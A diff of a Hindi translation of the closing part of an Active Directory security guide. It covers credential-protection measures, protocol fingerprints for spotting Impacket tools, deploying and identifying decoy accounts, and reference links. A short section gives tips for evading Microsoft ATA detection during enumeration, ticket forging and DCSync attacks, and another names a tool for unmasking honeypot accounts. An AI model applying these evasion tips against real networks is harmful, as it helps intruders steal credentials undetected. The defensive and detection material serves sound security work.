+### <span class="translation-source-anchor" id="defensive-measures-for-credential-protection"></span>**क्रेडेंशियल सुरक्षा के लिए बचाव उपाय**
 
-- **Domain Admins पर पाबंदियाँ**: यह अनुशंसित है कि Domain Admins को केवल Domain Controllers में login करने की अनुमति हो और अन्य hosts पर उनका उपयोग न किया जाए।
-- **Service Account के Privileges**: सुरक्षा बनाए रखने के लिए services को Domain Admin (DA) privileges के साथ नहीं चलाना चाहिए।
-- **Privileges की समय-सीमा**: DA privileges की ज़रूरत वाले tasks के लिए, उनकी अवधि सीमित होनी चाहिए। ऐसा इस तरह किया जा सकता है: `Add-ADGroupMember -Identity ‘Domain Admins’ -Members newDA -MemberTimeToLive (New-TimeSpan -Minutes 20)`
-- **LDAP relay mitigation**: Event IDs 2889/3074/3075 का audit करें, फिर DCs/clients पर LDAP signing और LDAPS channel binding लागू करें, ताकि LDAP MITM/relay attempts रोके जा सकें।
+- **डोमेन एडमिन पर प्रतिबंध**: यह अनुशंसा की जाती है कि डोमेन एडमिन को केवल डोमेन कंट्रोलर पर लॉग इन करने की अनुमति हो और अन्य होस्ट पर उनका उपयोग न किया जाए।
+- **सर्विस अकाउंट के विशेषाधिकार**: सुरक्षा बनाए रखने के लिए सेवाएँ डोमेन एडमिन (DA) विशेषाधिकारों के साथ नहीं चलनी चाहिए।
+- **विशेषाधिकारों की समय-सीमा**: जिन कार्यों के लिए DA विशेषाधिकारों की आवश्यकता होती है, उनकी अवधि सीमित होनी चाहिए। यह इस तरह किया जा सकता है: `Add-ADGroupMember -Identity ‘Domain Admins’ -Members newDA -MemberTimeToLive (New-TimeSpan -Minutes 20)`
+- **LDAP रिले को कम करने के उपाय**: इवेंट ID 2889/3074/3075 का ऑडिट करें और फिर LDAP MITM/रिले प्रयासों को रोकने के लिए DC/क्लाइंट पर LDAP साइनिंग तथा LDAPS चैनल बाइंडिंग लागू करें।
 
 {{#ref}}
 ldap-signing-and-channel-binding.md
 {{#endref}}
 
-### Impacket गतिविधि की protocol-level fingerprinting
+### <span class="translation-source-anchor" id="protocol-level-fingerprinting-of-impacket-activity"></span>Impacket गतिविधि की प्रोटोकॉल-स्तरीय पहचान
 
-अगर आप आम AD tradecraft का पता लगाना चाहते हैं, तो **केवल operator के नियंत्रण वाले artifacts** जैसे renamed binaries, service names, temp batch files, या output paths पर निर्भर **न रहें**। देखें कि वैध Windows clients [Kerberos](kerberos-authentication.md), [NTLM](../ntlm/README.md), SMB, LDAP, DCE/RPC, और WMI traffic कैसे बनाते हैं, फिर ऐसे **implementation quirks** खोजें जो operator द्वारा `psexec.py`, `wmiexec.py`, `dcomexec.py`, `atexec.py`, या `ntlmrelayx.py` संपादित करने के बाद भी बने रहते हैं।<sup>[[8]](#references)</sup>
+यदि आप आम AD ट्रेडक्राफ़्ट का पता लगाना चाहते हैं, तो **केवल ऑपरेटर के नियंत्रण वाले आर्टिफ़ैक्ट पर निर्भर न रहें** , जैसे कि बदले हुए बाइनरी नाम, सेवा नाम, अस्थायी बैच फ़ाइलें या आउटपुट पथ। पहले यह तय करें कि वैध Windows क्लाइंट [Kerberos](kerberos-authentication.md), [NTLM](../ntlm/README.md), SMB, LDAP, DCE/RPC और WMI ट्रैफ़िक कैसे बनाते हैं; फिर ऐसे **कार्यान्वयन संबंधी विचित्र पैटर्न** खोजें जो ऑपरेटर द्वारा `psexec.py` में बदलाव करने के बाद भी बने रहते हैं, `wmiexec.py`, `dcomexec.py`, `atexec.py` या `ntlmrelayx.py`।<sup>[[8]](#references)</sup>
 
-- **उच्च-विश्वास वाले standalone candidates** (अपने baseline के विरुद्ध जाँच के बाद):
-  - `auth_context_id = 79231 + ctx_id` का उपयोग करने वाला authenticated DCE/RPC
-  - `0xff` से भरी DCE/RPC authentication padding
-  - LDAP Kerberos binds, जिनमें raw Kerberos `AP-REQ` सीधे SPNEGO `mechToken` में रखा जाता है
-  - ASCII जैसे दिखने वाले `ClientGuid` values वाले SMB2/3 negotiate requests
+- **उच्च-विश्वसनीयता वाले स्वतंत्र संकेत** (अपने स्वयं के बेसलाइन से सत्यापन के बाद):
+  - `auth_context_id = 79231 + ctx_id` का उपयोग करके प्रमाणीकृत DCE/RPC
+  - `0xff` से भरा हुआ DCE/RPC प्रमाणीकरण पैडिंग
+  - LDAP Kerberos बाइंड, जो एक raw Kerberos `AP-REQ` को सीधे SPNEGO `mechToken` में रखते हैं
+  - ASCII जैसे दिखने वाले `ClientGuid` मानों वाले SMB2/3 negotiate अनुरोध
   - गैर-मानक namespace `//./root/cimv2` का उपयोग करने वाला WMI `IWbemLevel1Login::NTLMLogin`
-  - Hardcoded Kerberos nonce values
-- **Correlation/scoring features के रूप में ज़्यादा उपयोगी**:
-  - Sparse या duplicated Kerberos etype lists, असामान्य/गायब `PA-DATA`, या TGS-REQ etype ordering जो native Windows से अलग हो
-  - ऐसे NTLM Type 1 messages जिनमें version info गायब हो, या Type 3 messages जिनमें host names null हों
-  - SPNEGO के बजाय DCE/RPC में भेजा गया raw NTLMSSP, DCE/RPC verification trailers का गायब होना, या SPNEGO/Kerberos OID mismatches
-  - एक ही host/user/session/time window से मिले ऐसे कई traits, किसी एक कमज़ोर field से कहीं ज़्यादा मज़बूत संकेत होते हैं
-- **इन्हें standalone alerts के बजाय enrichment के रूप में इस्तेमाल करें**:
-  - Default filenames, output paths, random service names, temporary batch names, default computer account names, और tool-specific HTTP/WebDAV/RDP/MSSQL strings
-  - Operators इन्हें आसानी से बदल सकते हैं; इनका सबसे अच्छा उपयोग यह समझाने में है कि cross-protocol cluster संदिग्ध क्यों है
-- **Operational notes**:
-  - इनमें से कुछ signals के लिए decrypted traffic, [PCAP/Zeek parsing](../../generic-methodologies-and-resources/basic-forensic-methodology/pcap-inspection/README.md), ETW, या service-side visibility की ज़रूरत होती है
-  - Alerts के रूप में लागू करने से पहले Samba/Linux clients, appliances, और legacy software के विरुद्ध जाँच करें
-  - Baseline पर भरोसा बढ़ने के साथ detections को enrichment -> hunting -> alerting के चरणों में आगे बढ़ाएँ
+  - हार्डकोड किए गए Kerberos nonce मान
+- **सहसंबंध/स्कोरिंग सुविधाओं के रूप में बेहतर**:
+  - कम या दोहराई गई Kerberos etype सूचियाँ, असामान्य/अनुपस्थित `PA-DATA`, या TGS-REQ etype क्रम, जो मूल Windows से अलग हो
+  - ऐसे NTLM Type 1 संदेश जिनमें संस्करण की जानकारी न हो, या ऐसे Type 3 संदेश जिनमें होस्ट नाम null हों
+  - SPNEGO के बजाय DCE/RPC में भेजा गया raw NTLMSSP, DCE/RPC verification trailers का न होना, या SPNEGO/Kerberos OID का मेल न खाना
+  - एक ही होस्ट/उपयोगकर्ता/सत्र/समय-अवधि से ऐसी कई विशेषताएँ, किसी एक कमज़ोर फ़ील्ड से कहीं अधिक मज़बूत संकेत देती हैं
+- **स्वतंत्र अलर्ट के रूप में नहीं, बल्कि अतिरिक्त संदर्भ के लिए उपयोग करें**:
+  - डिफ़ॉल्ट फ़ाइल नाम, आउटपुट पथ, यादृच्छिक सेवा नाम, अस्थायी बैच नाम, डिफ़ॉल्ट कंप्यूटर खाता नाम और टूल-विशिष्ट HTTP/WebDAV/RDP/MSSQL स्ट्रिंग
+  - ऑपरेटर इन्हें आसानी से बदल सकते हैं; इनका सर्वोत्तम उपयोग यह समझाने में है कि विभिन्न प्रोटोकॉल में फैला कोई क्लस्टर संदिग्ध क्यों है
+- **परिचालन संबंधी टिप्पणियाँ**:
+  - इनमें से कुछ संकेतों के लिए डिक्रिप्ट किया गया ट्रैफ़िक, [PCAP/Zeek पार्सिंग](../../generic-methodologies-and-resources/basic-forensic-methodology/pcap-inspection/README.md), ETW या सेवा-पक्ष की दृश्यता आवश्यक है
+  - अलर्ट में शामिल करने से पहले Samba/Linux क्लाइंट, उपकरणों और पुराने सॉफ़्टवेयर के साथ सत्यापन करें
+  - बेसलाइन पर भरोसा बढ़ने के साथ-साथ डिटेक्शन को अतिरिक्त संदर्भ से हंटिंग और फिर अलर्टिंग तक ले जाएँ
 
-### **Deception Techniques लागू करना**
+### <span class="translation-source-anchor" id="implementing-deception-techniques"></span>**धोखे की तकनीकों को लागू करना**
 
-- Deception लागू करने में decoy users या computers जैसे traps तैयार करना शामिल है, जिनमें passwords कभी expire न होने या Trusted for Delegation के रूप में चिह्नित होने जैसी विशेषताएँ होती हैं। विस्तृत तरीके में खास rights वाले users बनाना या उन्हें high privilege groups में जोड़ना शामिल है।<sup>[[2]](#references)</sup>
-- इसका एक व्यावहारिक उदाहरण इन जैसे tools का उपयोग है: `Create-DecoyUser -UserFirstName user -UserLastName manager-uncommon -Password Pass@123 | DeployUserDeception -UserFlag PasswordNeverExpires -GUID d07da11f-8a3d-42b6-b0aa-76c962be719a -Verbose`
-- Deception techniques लागू करने के बारे में और जानकारी [GitHub पर Deploy-Deception](https://github.com/samratashok/Deploy-Deception) पर मिल सकती है।
+- धोखे की तकनीकों को लागू करने में जाल बिछाना शामिल है, जैसे कि ऐसे दिखावटी उपयोगकर्ता या कंप्यूटर बनाना जिनकी विशेषताओं में कभी समाप्त न होने वाले पासवर्ड या Delegation के लिए Trusted के रूप में चिह्नित होना शामिल हो। विस्तृत तरीके में विशिष्ट अधिकारों वाले उपयोगकर्ता बनाना या उन्हें उच्च-विशेषाधिकार समूहों में जोड़ना शामिल है।<sup>[[2]](#references)</sup>
+- एक व्यावहारिक उदाहरण में इन जैसे टूल का उपयोग शामिल है: `Create-DecoyUser -UserFirstName user -UserLastName manager-uncommon -Password Pass@123 | DeployUserDeception -UserFlag PasswordNeverExpires -GUID d07da11f-8a3d-42b6-b0aa-76c962be719a -Verbose`
+- धोखे की तकनीकों को लागू करने के बारे में अधिक जानकारी [GitHub पर Deploy-Deception](https://github.com/samratashok/Deploy-Deception) में मिल सकती है।
 
-### **Deception की पहचान करना**
+### <span class="translation-source-anchor" id="identifying-deception"></span>**धोखे की पहचान करना**
 
-- **User Objects के लिए**: संदिग्ध संकेतों में असामान्य ObjectSID, कम logons, creation dates, और bad password counts शामिल हैं।
-- **सामान्य संकेत**: संभावित decoy objects के attributes की तुलना वास्तविक objects से करने पर विसंगतियाँ सामने आ सकती हैं। [HoneypotBuster](https://github.com/JavelinNetworks/HoneypotBuster) जैसे tools ऐसी deception की पहचान करने में मदद कर सकते हैं।
+- **उपयोगकर्ता ऑब्जेक्ट के लिए**: संदिग्ध संकेतों में असामान्य ObjectSID, कम बार लॉगऑन, निर्माण की तारीखें और खराब पासवर्ड प्रयासों की कम संख्या शामिल हैं।
+- **सामान्य संकेत**: संभावित दिखावटी ऑब्जेक्ट के एट्रिब्यूट की तुलना वास्तविक ऑब्जेक्ट के एट्रिब्यूट से करने पर विसंगतियाँ सामने आ सकती हैं। [HoneypotBuster](https://github.com/JavelinNetworks/HoneypotBuster) जैसे टूल ऐसी धोखाधड़ी की पहचान करने में मदद कर सकते हैं।
 
-### **Detection Systems को bypass करना**
+### <span class="translation-source-anchor" id="bypassing-detection-systems"></span>**डिटेक्शन प्रणालियों को चकमा देना**
 
-- **Microsoft ATA Detection Bypass**:
-  - **User Enumeration**: ATA detection से बचने के लिए Domain Controllers पर session enumeration न करें।
-  - **Ticket Impersonation**: Ticket बनाने के लिए **aes** keys का उपयोग detection से बचने में मदद करता है, क्योंकि इससे NTLM पर downgrade नहीं करना पड़ता।
-  - **DCSync Attacks**: ATA detection से बचने के लिए किसी non-Domain Controller से execute करने की सलाह दी जाती है, क्योंकि Domain Controller से सीधे execute करने पर alerts trigger होंगे।
+- **Microsoft ATA पहचान से बचाव**:
+  - **उपयोगकर्ता गणना**: ATA की पहचान से बचने के लिए डोमेन कंट्रोलर पर सत्रों की गणना से बचें।
+  - **टिकट प्रतिरूपण**: टिकट बनाने के लिए **aes** कुंजियों का उपयोग करने से NTLM पर डाउनग्रेड किए बिना पहचान से बचने में मदद मिलती है।
+  - **DCSync हमले**: ATA की पहचान से बचने के लिए गैर-डोमेन कंट्रोलर से हमले को अंजाम देने की सलाह दी जाती है, क्योंकि डोमेन कंट्रोलर से सीधे ऐसा करने पर अलर्ट ट्रिगर होंगे।
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
-- [1] [Domain Trusts पर हमला करने की मार्गदर्शिका](https://blog.harmj0y.net/redteaming/a-guide-to-attacking-domain-trusts/)
-- [2] [Active Directory में Deception के लिए Trusts गढ़ना](https://www.labofapenetrationtester.com/2018/10/deploy-deception.html)
-- [3] [Domain Admin से Enterprise Admin तक](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/child-domain-da-to-ea-in-parent-domain)
-- [4] [LDAP BOF Collection – Active Directory Exploitation के लिए In-Memory LDAP Toolkit](https://github.com/P0142/LDAP-Bof-Collection)
-- [5] [TrustedSec – Holy Shuck! NTLM Hashes को Wordlist के रूप में हथियार बनाना](https://trustedsec.com/blog/holy-shuck-weaponizing-ntlm-hashes-as-a-wordlist)
-- [6] [Barbhack 2025 CTF (NetExec AD Lab) – Pirates](https://0xdf.gitlab.io/2026/01/29/barbhack-2025-ctf.html)
+- [1] [डोमेन ट्रस्ट पर हमलों के लिए एक मार्गदर्शिका](https://blog.harmj0y.net/redteaming/a-guide-to-attacking-domain-trusts/)
+- [2] [Active Directory में धोखे के लिए ट्रस्ट गढ़ना](https://www.labofapenetrationtester.com/2018/10/deploy-deception.html)
+- [3] [डोमेन एडमिन से एंटरप्राइज़ एडमिन तक](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/child-domain-da-to-ea-in-parent-domain)
+- [4] [LDAP BOF संग्रह – Active Directory के शोषण के लिए इन-मेमोरी LDAP टूलकिट](https://github.com/P0142/LDAP-Bof-Collection)
+- [5] [TrustedSec – Holy Shuck! NTLM हैश को शब्दसूची के रूप में हथियार बनाना](https://trustedsec.com/blog/holy-shuck-weaponizing-ntlm-hashes-as-a-wordlist)
+- [6] [Barbhack 2025 CTF (NetExec AD लैब) – समुद्री लुटेरे](https://0xdf.gitlab.io/2026/01/29/barbhack-2025-ctf.html)
 - [7] [Hashcat](https://github.com/hashcat/hashcat)
 - [8] [ThatTotallyRealMyth/Impacket-IoCs – Impacket का विश्लेषण](https://github.com/ThatTotallyRealMyth/Impacket-IoCs)
-- [9] [rub-softsec/onelogon - Onelogon: Netlogon के ज़रिए Active Directory Accounts पर कब्ज़ा करना](https://github.com/rub-softsec/onelogon)
-- [10] [Microsoft - CVE-2020-1472 से संबंधित Netlogon secure channel connections में बदलावों को कैसे प्रबंधित करें](https://support.microsoft.com/en-us/topic/how-to-manage-the-changes-in-netlogon-secure-channel-connections-associated-with-cve-2020-1472-f7e8cc17-0309-1d6a-304e-5ba73cd1a11e)
-- [11] [भूले हुए Null Session और MS-RPC interfaces की पड़ताल](https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2024/05/22190247/A-journey-into-forgotten-Null-Session-and-MS-RPC-interfaces.pdf)
-- [12] [क्या SID filter domains के बीच security boundary है? (भाग 4) - SID filtering bypass पर शोध](https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-4)
-- [13] [क्या SID filter domains के बीच security boundary है? (भाग 5) - Golden GMSA trust attack - child से parent तक](https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-5)
-- [14] [क्या SID filter domains के बीच security boundary है? (भाग 6) - Schema change trust attack - child से parent तक](https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-6)
+- [9] [rub-softsec/onelogon - Onelogon: Netlogon के ज़रिए Active Directory खातों पर कब्ज़ा](https://github.com/rub-softsec/onelogon)
+- [10] [Microsoft - CVE-2020-1472 से जुड़ी Netlogon सुरक्षित चैनल कनेक्शनों में बदलावों का प्रबंधन कैसे करें](https://support.microsoft.com/en-us/topic/how-to-manage-the-changes-in-netlogon-secure-channel-connections-associated-with-cve-2020-1472-f7e8cc17-0309-1d6a-304e-5ba73cd1a11e)
+- [11] [भूले-बिसरे Null Session और MS-RPC इंटरफ़ेस की पड़ताल](https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2024/05/22190247/A-journey-into-forgotten-Null-Session-and-MS-RPC-interfaces.pdf)
+- [12] [क्या SID फ़िल्टर डोमेन के बीच सुरक्षा सीमा है? (भाग 4) - SID फ़िल्टरिंग को दरकिनार करने पर शोध](https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-4)
+- [13] [क्या SID फ़िल्टर डोमेन के बीच सुरक्षा सीमा है? (भाग 5) - Golden GMSA ट्रस्ट हमला - चाइल्ड से पैरेंट तक](https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-5)
+- [14] [क्या SID फ़िल्टर डोमेन के बीच सुरक्षा सीमा है? (भाग 6) - स्कीमा परिवर्तन वाला ट्रस्ट हमला - चाइल्ड से पैरेंट तक](https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-6)
 - [15] [ESC5 के साथ DA से EA तक](https://specterops.io/blog/2023/05/16/from-da-to-ea-with-esc5/)
-- [16] [AD CS का दुरुपयोग करके 5 मिनट में child domain के admins से enterprise admins तक पहुँचना: आगे की जानकारी](https://www.pkisolutions.com/escalating-from-child-domains-admins-to-enterprise-admins-in-5-minutes-by-abusing-ad-cs-a-follow-up/)
-- [17] [आस्तीन में एक ACE: Active Directory DACL Backdoors डिज़ाइन करना](https://specterops.io/assets/resources/an_ace_up_the_sleeve.pdf)
-- [18] [NetExec pre2k module का source](https://github.com/Pennyw0rth/NetExec/blob/main/nxc/modules/pre2k.py)
-- [19] [Microsoft ADSchema - msDS-GroupMSAMembership attribute](https://learn.microsoft.com/en-us/windows/win32/adschema/a-msds-groupmsamembership)
-- [20] [0xdf - HTB Pirate](https://0xdf.gitlab.io/2026/09/05/htb-pirate.html)
+- [16] [AD CS का दुरुपयोग करके 5 मिनट में चाइल्ड डोमेन के एडमिन से एंटरप्राइज़ एडमिन तक पहुँचना: एक अनुवर्ती लेख](https://www.pkisolutions.com/escalating-from-child-domains-admins-to-enterprise-admins-in-5-minutes-by-abusing-ad-cs-a-follow-up/)
+- [17] [आस्तीन में एक ACE: Active Directory DACL बैकडोर डिज़ाइन करना](https://specterops.io/assets/resources/an_ace_up_the_sleeve.pdf)
+- [18] [NetExec pre2k मॉड्यूल का स्रोत](https://github.com/Pennyw0rth/NetExec/blob/main/nxc/modules/pre2k.py)
+- [19] [Microsoft ADSchema - msDS-GroupMSAMembership एट्रिब्यूट](https://learn.microsoft.com/en-us/windows/win32/adschema/a-msds-groupmsamembership)
+- [20] [0xdf - HTB समुद्री डाकू](https://0xdf.gitlab.io/2026/09/05/htb-pirate.html)
